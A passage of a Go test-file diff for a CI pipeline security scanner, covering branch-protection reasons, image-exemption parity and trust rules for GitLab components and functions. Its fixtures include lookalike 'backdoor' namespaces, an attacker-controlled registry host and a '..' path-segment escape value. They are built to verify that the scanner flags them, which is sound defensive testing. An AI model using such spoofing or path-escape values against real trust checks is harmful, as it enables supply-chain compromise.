-	if f, _ := engine.Evaluate(context.Background(), unknown, nil); countCode(f, "ISSUE-202") != 0 {
+	if f, _ := evaluateStrict(engine, context.Background(), unknown, nil); countCode(f, "ISSUE-202") != 0 {
 		t.Fatalf("expected 0 ISSUE-202 findings when the settings listing is unreadable")
 	}
 }
@@ -1687,7 +2230,7 @@ func TestIssue505_BranchNonCompliant(t *testing.T) {
 			{Name: "unprotected", Protected: false},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1713,6 +2256,29 @@ func TestIssue505_BranchNonCompliant(t *testing.T) {
 	raw, _ := mainF.Data["reasons"].([]interface{})
 	if len(raw) != 2 {
 		t.Fatalf("expected 2 sub-reasons for main, got %v (Data=%v)", raw, mainF.Data)
+	}
+	// The reason strings themselves, not merely how many there are. These are
+	// prose a reader sees under the headline on the issues page, and the count
+	// does not move when their wording does: the force-push reason lost its
+	// "(should be disabled)" fix guidance in this branch and nothing noticed
+	// (PR #484 re-review). The corpus lint now reads these too, so this
+	// assertion pins the exact text and the lint holds any future wording to
+	// the same sentence rules as a message.
+	wantReasons := map[string]bool{
+		"Force push is allowed":               false,
+		"Code owner approval is not required": false,
+	}
+	for _, r := range toStringSlice(mainF.Data["reasons"]) {
+		if _, known := wantReasons[r]; !known {
+			t.Errorf("unexpected ISSUE-505 reason for main: %q", r)
+			continue
+		}
+		wantReasons[r] = true
+	}
+	for reason, seen := range wantReasons {
+		if !seen {
+			t.Errorf("missing ISSUE-505 reason for main: %q (got %v)", reason, toStringSlice(mainF.Data["reasons"]))
+		}
 	}
 	if hits["compliant"] || hits["unprotected"] {
 		t.Fatalf("unexpected flag on compliant/unprotected: %v", hits)
@@ -1742,7 +2308,7 @@ func TestIssue505_AccessLevelStrictestPolicy(t *testing.T) {
 			{Name: "main", Protected: true, MinPushAccessLevel: 40, MinMergeAccessLevel: 40, ProtectionDetailsKnown: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1751,8 +2317,8 @@ func TestIssue505_AccessLevelStrictestPolicy(t *testing.T) {
 	}
 	reasons := toStringSlice(findings[0].Data["reasons"])
 	want := map[string]bool{
-		"Merge access level is too low (40, minimum: 0)": false,
-		"Push access level is too low (40, minimum: 0)":  false,
+		"Merge access level 40 is more permissive than the configured 0": false,
+		"Push access level 40 is more permissive than the configured 0":  false,
 	}
 	for _, r := range reasons {
 		if _, ok := want[r]; ok {
@@ -1787,7 +2353,7 @@ func TestIssue505_AccessLevelSkipsWhenIRZero(t *testing.T) {
 			{Name: "main", Protected: true, ProtectionDetailsKnown: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1855,7 +2421,7 @@ func TestIssue505_DetailUnknownAbstainsButIssue501StillFires(t *testing.T) {
 			{Name: "feature", Protected: false},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1903,7 +2469,7 @@ func TestIssue505_NotInPolicyScope(t *testing.T) {
 			{Name: "main", Protected: true, AllowForcePush: true, ProtectionDetailsKnown: true},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1937,7 +2503,7 @@ func TestIssue404_IncludesForbiddenVersion(t *testing.T) {
 			{Kind: "hardcoded", Source: "plumber/d", Ref: "main"}, // skipped
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -1988,7 +2554,7 @@ func TestIssue401_HardcodedJobs(t *testing.T) {
 			{Name: "deploy"}, // unknown origin — not flagged
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2106,7 +2672,7 @@ func TestNewV4SubjectValues(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -2137,6 +2703,127 @@ func assertNoJob(t *testing.T, findings []opaengine.Finding, code string) {
 	}
 	if count == 0 {
 		t.Fatalf("%s: no findings with this code, assertNoJob passes vacuously", code)
+	}
+}
+
+// missingGroupsOf reads the `missingGroups` payload the three "a required thing
+// is missing" rules carry (ISSUE-405, ISSUE-408, ISSUE-417; row 107 of the
+// platform QUESTIONS queue, 2026-09-18): one list per DNF alternative, in
+// config order, holding that alternative's missing entries. Rego hands it over
+// as a list of lists of strings, so the conversion is the assertion's first
+// guard.
+func missingGroupsOf(t *testing.T, f opaengine.Finding) [][]string {
+	t.Helper()
+	raw, ok := f.Data["missingGroups"].([]any)
+	if !ok {
+		t.Fatalf("%s: missingGroups = %#v, want a list of groups", f.Code, f.Data["missingGroups"])
+	}
+	groups := make([][]string, 0, len(raw))
+	for i, group := range raw {
+		inner, ok := group.([]any)
+		if !ok {
+			t.Fatalf("%s: missingGroups[%d] = %#v, want a list of entries", f.Code, i, group)
+		}
+		entries := make([]string, 0, len(inner))
+		for j, entry := range inner {
+			value, ok := entry.(string)
+			if !ok {
+				t.Fatalf("%s: missingGroups[%d][%d] = %#v, want a string", f.Code, i, j, entry)
+			}
+			entries = append(entries, value)
+		}
+		groups = append(groups, entries)
+	}
+	return groups
+}
+
+// assertOneMissingGroupsFinding pins what a "no required group is satisfied"
+// rule emits (row 107): exactly ONE finding per rule evaluation, whatever the
+// number of missing entries, those entries carried as data in config order, and
+// a message naming all of them. absentKeys are the per-entry subject keys the
+// rules used to emit one finding each for: they must be gone, because a single
+// finding covering the whole policy has no single subject. file and job stay
+// empty, a missing template, component or action being neither.
+func assertOneMissingGroupsFinding(t *testing.T, findings []opaengine.Finding, code, wantMessage string, wantGroups [][]string, absentKeys ...string) {
+	t.Helper()
+	matched := make([]opaengine.Finding, 0, 1)
+	for _, f := range findings {
+		if f.Code == code {
+			matched = append(matched, f)
+		}
+	}
+	if len(matched) != 1 {
+		t.Fatalf("%s: got %d findings, want exactly 1 for the whole rule: %+v", code, len(matched), matched)
+	}
+	f := matched[0]
+	if f.Message != wantMessage {
+		t.Errorf("%s: message =\n\t%q\nwant\n\t%q", code, f.Message, wantMessage)
+	}
+	if f.Severity != "high" {
+		t.Errorf("%s: severity = %q, want high", code, f.Severity)
+	}
+	got := missingGroupsOf(t, f)
+	if len(got) != len(wantGroups) {
+		t.Fatalf("%s: missingGroups = %v, want %v", code, got, wantGroups)
+	}
+	for i := range wantGroups {
+		if !slices.Equal(got[i], wantGroups[i]) {
+			t.Errorf("%s: missingGroups[%d] = %v, want %v", code, i, got[i], wantGroups[i])
+		}
+	}
+	for _, key := range absentKeys {
+		if value, present := f.Data[key]; present {
+			t.Errorf("%s: data still carries %q = %#v; one finding per rule has no single subject", code, key, value)
+		}
+	}
+	if f.File != "" {
+		t.Errorf("%s: file = %q, want empty: this finding is not about a file", code, f.File)
+	}
+	assertNoJob(t, findings, code)
+}
+
+// assertOverrideEvidence pins what an overridden-include finding says about the
+// override (row 85, platform QUESTIONS, 2026-09-16): the fingerprint of the
+// override content, so a consumer can tell the same override from a changed
+// one, and the overridden jobs by name and key so a reader knows what moved.
+// The content itself never travels: the values are local analysis material
+// that feeds the fingerprint, and a finding is published.
+// absentContent is the overridden value the fixture declares: it must appear
+// nowhere in the published finding.
+func assertOverrideEvidence(t *testing.T, findings []opaengine.Finding, code, wantFingerprint, wantJobs, absentContent string) {
+	t.Helper()
+	if wantFingerprint == "" {
+		t.Fatalf("%s: the expected fingerprint is empty, the assertion would pass vacuously", code)
+	}
+	count := 0
+	for _, f := range findings {
+		if f.Code != code {
+			continue
+		}
+		count++
+		if got, _ := f.Data["overrideFingerprint"].(string); got != wantFingerprint {
+			t.Errorf("%s: overrideFingerprint = %q, want %q", code, got, wantFingerprint)
+		}
+		gotJobs, err := json.Marshal(f.Data["overriddenJobs"])
+		if err != nil {
+			t.Fatalf("%s: marshal overriddenJobs: %v", code, err)
+		}
+		if string(gotJobs) != wantJobs {
+			t.Errorf("%s: overriddenJobs = %s, want %s", code, gotJobs, wantJobs)
+		}
+		raw, err := json.Marshal(f)
+		if err != nil {
+			t.Fatalf("%s: marshal finding: %v", code, err)
+		}
+		if strings.Contains(string(raw), "values") {
+			t.Errorf("%s: the finding must not carry a values key, got %s", code, raw)
+		}
+		if strings.Contains(string(raw), absentContent) {
+			t.Errorf("%s: the finding must not carry the overridden content %q, got %s", code, absentContent, raw)
+		}
+	}
+	if count == 0 {
+		t.Fatalf("%s: no findings with this code, assertOverrideEvidence passes vacuously", code)
 	}
 }
 
@@ -2171,7 +2858,7 @@ func TestIssue101_ImageAuthorizedSources(t *testing.T) {
 				Provider: ir.ProviderGitLab,
 				Jobs:     []ir.Job{{Name: "build", Image: &tc.image}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -2185,6 +2872,85 @@ func TestIssue101_ImageAuthorizedSources(t *testing.T) {
 				t.Fatalf("%s: expected violation=%v, got %v (findings=%+v)", tc.name, tc.expected, found, findings)
 			}
 		})
+	}
+}
+
+// TestImageExemptParity pins the exemptImages matching of ISSUE-102 and
+// ISSUE-103 to utils.ImageExempt, which the stat lines use to leave the
+// same images out of their counts. Images are hand-built IR so each
+// registry spelling the collectors emit (empty, docker.io, unknown, a host)
+// is covered; both rules must stay silent exactly where the Go matcher
+// says the image is exempt.
+func TestImageExemptParity(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	patterns := []string{
+		"ghcr.io/my-org/report-tool",
+		"debian",
+		"quay.io/prometheus/*",
+		"docker.io/library/redis",
+		"*/busybox",
+		"${CI_REGISTRY}/team/tool",
+	}
+	cfg := map[string]any{
+		"imageMutableTag": map[string]any{"forbiddenTags": []string{"latest"}},
+		"containerImageMustNotUseForbiddenTags": map[string]any{
+			"mustBePinnedByDigest": true,
+			"exemptImages":         patterns,
+		},
+	}
+	images := []ir.Image{
+		{Name: "ghcr.io/my-org/report-tool"},
+		{Name: "my-org/report-tool", Registry: "ghcr.io"},
+		{Name: "ghcr.io/my-org/report-tool-extra"},
+		{Name: "debian"},
+		{Name: "debian", Registry: "docker.io"},
+		{Name: "library/debian"},
+		{Name: "docker.io/library/debian"},
+		{Name: "index.docker.io/debian"},
+		{Name: "public.ecr.aws/docker/library/debian"},
+		{Name: "debian-slim"},
+		{Name: "quay.io/prometheus/busybox"},
+		{Name: "prometheus/team/busybox", Registry: "quay.io"},
+		{Name: "quay.io/other/tool"},
+		{Name: "redis"},
+		{Name: "redis", Registry: "docker.io"},
+		{Name: "busybox"},
+		{Name: "my-org/tool", Registry: "unknown"},
+		{Name: "$CI_REGISTRY/team/tool"},
+		{Name: "localhost:5000/debian"},
+		{Name: "alpine"},
+	}
+	forbidden := []string{"latest"}
+	for _, img := range images {
+		// An exemption covers an exempt image on a forbidden tag only: on
+		// `latest` both rules stay silent exactly where the Go matcher
+		// exempts; on `v1.0.2` nothing is exempt and ISSUE-103 fires.
+		for _, tag := range []string{"latest", "v1.0.2"} {
+			img.Tag = tag
+			t.Run(img.Registry+"|"+img.Name+":"+tag, func(t *testing.T) {
+				pipeline := &ir.NormalizedPipeline{
+					Provider: ir.ProviderGitLab,
+					Jobs:     []ir.Job{{Name: "build", Image: &img}},
+				}
+				findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+				if err != nil {
+					t.Fatalf("evaluate: %v", err)
+				}
+				exempt := utils.ImageExempt(patterns, forbidden, img.Registry, img.Name, img.Tag)
+				fired := func(code string) bool {
+					return slices.ContainsFunc(findings, func(f opaengine.Finding) bool { return f.Code == code })
+				}
+				if want := !exempt && tag == "latest"; fired("ISSUE-102") != want {
+					t.Errorf("ISSUE-102 fired=%v, want %v (utils.ImageExempt=%v)", fired("ISSUE-102"), want, exempt)
+				}
+				if want := !exempt; fired("ISSUE-103") != want {
+					t.Errorf("ISSUE-103 fired=%v, want %v (utils.ImageExempt=%v)", fired("ISSUE-103"), want, exempt)
+				}
+			})
+		}
 	}
 }
 
@@ -2228,7 +2994,7 @@ func TestImageRepoIdentityValue(t *testing.T) {
 				Provider: ir.ProviderGitLab,
 				Jobs:     []ir.Job{{Name: "build", Image: &tc.image}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -2237,6 +3003,708 @@ func TestImageRepoIdentityValue(t *testing.T) {
 			assertSubjectKey(t, findings, "ISSUE-103", "imageRepo", []string{tc.wantRepo})
 		})
 	}
+}
+
+// TestIssue414_ComponentAuthorizedSources exercises
+// component_authorized_sources.rego directly against hand-built
+// ir.Include entries — the lightweight parseGitLabCI test parser used
+// by runGitLabPolicyCases does not parse `include:` (same situation
+// ISSUE-101 hit for job.image.Registry).
+func TestIssue414_ComponentAuthorizedSources(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+
+	cases := []struct {
+		name        string
+		inc         ir.Include
+		projectPath string
+		cfg         map[string]any
+		expected    bool
+	}{
+		{
+			name: "trusted_allowlist",
+			inc:  ir.Include{Kind: "component", Source: "gitlab.example.com/my-group/my-project/ci-component"},
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustedComponents": []string{"gitlab.example.com/my-group/my-project/*"},
+				},
+			},
+			expected: false,
+		},
+		{
+			name: "untrusted_external",
+			inc:  ir.Include{Kind: "component", Source: "gitlab.example.com/attacker/evil-component"},
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustedComponents": []string{"gitlab.example.com/my-group/my-project/*"},
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "trust_same_group_root_namespace",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/my-group/other-project/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents": true,
+					"instanceHost":             "gitlab.example.com",
+				},
+			},
+			expected: false,
+		},
+		{
+			// A different root namespace (top-level group) must NOT be
+			// trusted, even on the same instance.
+			name:        "trust_same_group_different_root_namespace",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/other-group/x/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents": true,
+					"instanceHost":             "gitlab.example.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			// GitLab resolves namespaces case-insensitively.
+			name:        "trust_same_group_mixed_case",
+			inc:         ir.Include{Kind: "component", Source: "GitLab.Example.com/My-Group/other-project/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents": true,
+					"instanceHost":             "gitlab.example.com",
+				},
+			},
+			expected: false,
+		},
+		{
+			// A ".." segment escapes the own namespace once the client
+			// normalizes the path: never trusted.
+			name:        "trust_same_group_dot_segment_escape",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/my-group/../attacker/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents": true,
+					"instanceHost":             "gitlab.example.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "trust_same_group_disabled",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/my-group/other-project/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents": false,
+					"instanceHost":             "gitlab.example.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "trust_same_instance_any_namespace",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/other-group/x/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents":    false,
+					"trustSameInstanceComponents": true,
+					"instanceHost":                "gitlab.example.com",
+				},
+			},
+			expected: false,
+		},
+		{
+			// A matching namespace path on a DIFFERENT instance host must
+			// not be trusted — host is checked, not just the path text.
+			name:        "different_instance_host_not_trusted",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/my-group/my-project/ci-component"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustSameGroupComponents":    true,
+					"trustSameInstanceComponents": true,
+					"instanceHost":                "gitlab.example.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "official_components_trusted",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/components/sast/sast"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": true,
+					"instanceHost":                  "gitlab.com",
+				},
+			},
+			expected: false,
+		},
+		{
+			name:        "official_components_untrusted_when_disabled",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/components/sast/sast"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": false,
+					"instanceHost":                  "gitlab.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "official_gitlab_org_trusted",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/gitlab-org/components/release/release"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": true,
+					"instanceHost":                  "gitlab.com",
+				},
+			},
+			expected: false,
+		},
+		{
+			// The namespace must match whole: a lookalike that merely
+			// starts with the official name is not trusted.
+			name:        "official_prefix_boundary_componentsx",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/componentsx/backdoor/backdoor"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": true,
+					"instanceHost":                  "gitlab.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name:        "official_prefix_boundary_components_evil",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.com/components-evil/backdoor/backdoor"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": true,
+					"instanceHost":                  "gitlab.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			// A same-named namespace on a self-hosted instance is run by
+			// that instance, not by GitLab.
+			name:        "official_namespace_on_self_hosted_not_trusted",
+			inc:         ir.Include{Kind: "component", Source: "gitlab.example.com/components/sast/sast"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustGitlabOfficialComponents": true,
+					"instanceHost":                  "gitlab.example.com",
+				},
+			},
+			expected: true,
+		},
+		{
+			name: "notation_normalization",
+			inc:  ir.Include{Kind: "component", Source: "$CI_SERVER_FQDN/my-group/my-project/ci-component"},
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustedComponents": []string{"${CI_SERVER_FQDN}/my-group/my-project/*"},
+				},
+			},
+			expected: false,
+		},
+		{
+			name: "non_component_kind_ignored",
+			inc:  ir.Include{Kind: "local", Source: "anything/untrusted"},
+			cfg: map[string]any{
+				"componentAuthorizedSources": map[string]any{
+					"trustedComponents": []string{"gitlab.example.com/my-group/my-project/*"},
+				},
+			},
+			expected: false,
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			pipeline := &ir.NormalizedPipeline{
+				Provider:    ir.ProviderGitLab,
+				ProjectPath: tc.projectPath,
+				Includes:    []ir.Include{tc.inc},
+			}
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, tc.cfg)
+			if err != nil {
+				t.Fatalf("evaluate: %v", err)
+			}
+			found := false
+			for _, f := range findings {
+				if f.Code == "ISSUE-414" {
+					found = true
+				}
+			}
+			if found != tc.expected {
+				t.Fatalf("%s: expected violation=%v, got %v (findings=%+v)", tc.name, tc.expected, found, findings)
+			}
+		})
+	}
+
+	// Identity pins (finding/identity): an untrusted component identifies on
+	// componentPath, like the other component controls (ISSUE-408/409), and
+	// never puts its source in the job field.
+	t.Run("identity_pins", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider:    ir.ProviderGitLab,
+			ProjectPath: "my-group/my-project",
+			Includes:    []ir.Include{{Kind: "component", Source: "gitlab.example.com/attacker/evil-component"}},
+		}
+		cfg := map[string]any{
+			"componentAuthorizedSources": map[string]any{
+				"trustedComponents": []string{"gitlab.example.com/my-group/my-project/*"},
+			},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertSubjectKey(t, findings, "ISSUE-414", "componentPath",
+			[]string{"gitlab.example.com/attacker/evil-component"})
+		assertNoJob(t, findings, "ISSUE-414")
+	})
+
+	// The finding names the include at its ref as its subject, the way the
+	// include fact and ISSUE-404 do, so the attack path on that include is
+	// the one it joins. It carries no occurrence severity and no pin
+	// reading, whatever the ref: the finding is about the source, and
+	// whether the ref can move is ISSUE-402/404's to judge.
+	t.Run("subject_without_pin_reading", func(t *testing.T) {
+		const source = "gitlab.example.com/attacker/evil-component"
+		const sha = "0123456789abcdef0123456789abcdef01234567"
+		for _, tc := range []struct {
+			name, ref, subject string
+		}{
+			{"pinned by sha", sha, source + "@" + sha},
+			{"on a version", "1.0.0", source + "@1.0.0"},
+			{"without a ref", "", source},
+		} {
+			pipeline := &ir.NormalizedPipeline{
+				Provider:    ir.ProviderGitLab,
+				ProjectPath: "my-group/my-project",
+				Includes:    []ir.Include{{Kind: "component", Source: source, Ref: tc.ref}},
+			}
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, map[string]any{"componentAuthorizedSources": map[string]any{}})
+			if err != nil {
+				t.Fatalf("%s: evaluate: %v", tc.name, err)
+			}
+			var got []opaengine.Finding
+			for _, f := range findings {
+				if f.Code == "ISSUE-414" {
+					got = append(got, f)
+				}
+			}
+			if len(got) != 1 {
+				t.Fatalf("%s: want one ISSUE-414 finding, got %+v", tc.name, findings)
+			}
+			f := got[0]
+			if f.Subject != tc.subject {
+				t.Errorf("%s: subject %q, want %q", tc.name, f.Subject, tc.subject)
+			}
+			for _, key := range []string{"occurrenceSeverity", "pinnedBySha"} {
+				if v, ok := f.Data[key]; ok {
+					t.Errorf("%s: carries %s %v, want none", tc.name, key, v)
+				}
+			}
+		}
+	})
+}
+
+// TestIssue415_FunctionAuthorizedSources exercises
+// function_authorized_sources.rego directly against hand-built
+// ir.Function entries, mirroring TestIssue414_ComponentAuthorizedSources
+// (the lightweight test parser doesn't parse `run:` either).
+func TestIssue415_FunctionAuthorizedSources(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+
+	cases := []struct {
+		name          string
+		fn            ir.Function
+		projectPath   string
+		registryHost  string
+		globalVars    map[string]string
+		jobVars       map[string]string
+		jobLocalVars  map[string]string
+		cfg           map[string]any
+		expectFinding bool
+	}{
+		{
+			name: "authorized_allowlist",
+			fn:   ir.Function{Name: "say_hi", Ref: "registry.gitlab.com/my-group/my-project/echo:1", Kind: "oci"},
+			cfg: map[string]any{
+				"functionAuthorizedSources": map[string]any{
+					"trustedFunctions": []string{"registry.gitlab.com/my-group/my-project/*"},
+				},
+			},
+			expectFinding: false,
+		},
+		{
+			name:          "unauthorized_oci",
+			fn:            ir.Function{Name: "say_hi", Ref: "registry.gitlab.com/attacker/evil:1", Kind: "oci"},
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{}},
+			expectFinding: true,
+		},
+		{
+			// Regression for PR #387 blocking issue #1: the legacy
+			// git-repository loading form (deprecated) must NOT bypass
+			// the trust check when the reference is also untrusted.
+			name:          "deprecated_and_untrusted_still_flagged",
+			fn:            ir.Function{Name: "say_hi", Ref: "gitlab.com/attacker/evil@v1.0.0", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true}},
+			expectFinding: true,
+		},
+		{
+			// Deprecated but otherwise trusted (same-group, same host):
+			// deprecation carries no weight in this control.
+			name:          "deprecated_but_trusted_not_flagged",
+			fn:            ir.Function{Name: "say_hi", Ref: "gitlab.com/my-group/my-project@v1.0.0", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: false,
+		},
+		{
+			// A configured registryHost is ignored: only the pipeline's,
+			// which comes from the GitLab API, anchors same-group trust.
+			name:          "config_registry_host_ignored",
+			fn:            ir.Function{Name: "say_hi", Ref: "registry.evil.example/my-group/backdoor:1", Kind: "oci"},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com", "registryHost": "registry.evil.example"}},
+			expectFinding: true,
+		},
+		{
+			// The structured `func: {git: {...}}` form, normalized by the
+			// collector to the short git form: same-group trust applies.
+			name:          "structured_git_own_namespace_trusted",
+			fn:            ir.Function{Name: "say_hi", Ref: "gitlab.com/my-group/funcs/-/echo@main", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: false,
+		},
+		{
+			name:          "structured_git_external_flagged",
+			fn:            ir.Function{Name: "say_hi", Ref: "gitlab.com/funcs/my-git-repo@main", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: true,
+		},
+		{
+			// A `func:` value the collector could not read is kept as
+			// Kind "unknown": it must fail closed, never be skipped.
+			name:          "unknown_reference_fails_closed",
+			fn:            ir.Function{Name: "say_hi", Ref: `{"oci":{"repository":"registry.gitlab.com/my-group/x"}}`, Kind: "unknown"},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: true,
+		},
+		{
+			name:          "local_ref_excluded",
+			fn:            ir.Function{Name: "say_hi", Ref: "./funcs/release/dry-run.yml", Kind: "local"},
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{}},
+			expectFinding: false,
+		},
+		{
+			// Same-group trust requires both the host AND the path to
+			// match — not the path alone. The OCI form lives on the
+			// registry host, not the web host, so it is the pipeline's
+			// registryHost (from the GitLab API) that anchors it.
+			name:          "same_group_host_and_path_match_trusted",
+			fn:            ir.Function{Name: "say_hi", Ref: "registry.gitlab.com/my-group/my-project/echo:1", Kind: "oci"},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: false,
+		},
+		{
+			// Without registryHost the web host alone cannot anchor an
+			// OCI ref: registryHost is what grants the trust above.
+			name:          "same_group_oci_ref_without_registry_host_untrusted",
+			fn:            ir.Function{Name: "say_hi", Ref: "registry.gitlab.com/my-group/my-project/echo:1", Kind: "oci"},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: true,
+		},
+		{
+			name:          "different_root_namespace_untrusted",
+			fn:            ir.Function{Name: "say_hi", Ref: "registry.gitlab.com/other-group/x/echo:1", Kind: "oci"},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: true,
+		},
+		{
+			// ISSUE-415 hardening regression: an attacker-controlled
+			// registry that names a top-level path segment after the
+			// victim's own root namespace must NOT be trusted just
+			// because the path (ignoring host) matches.
+			name:          "same_group_different_host_untrusted",
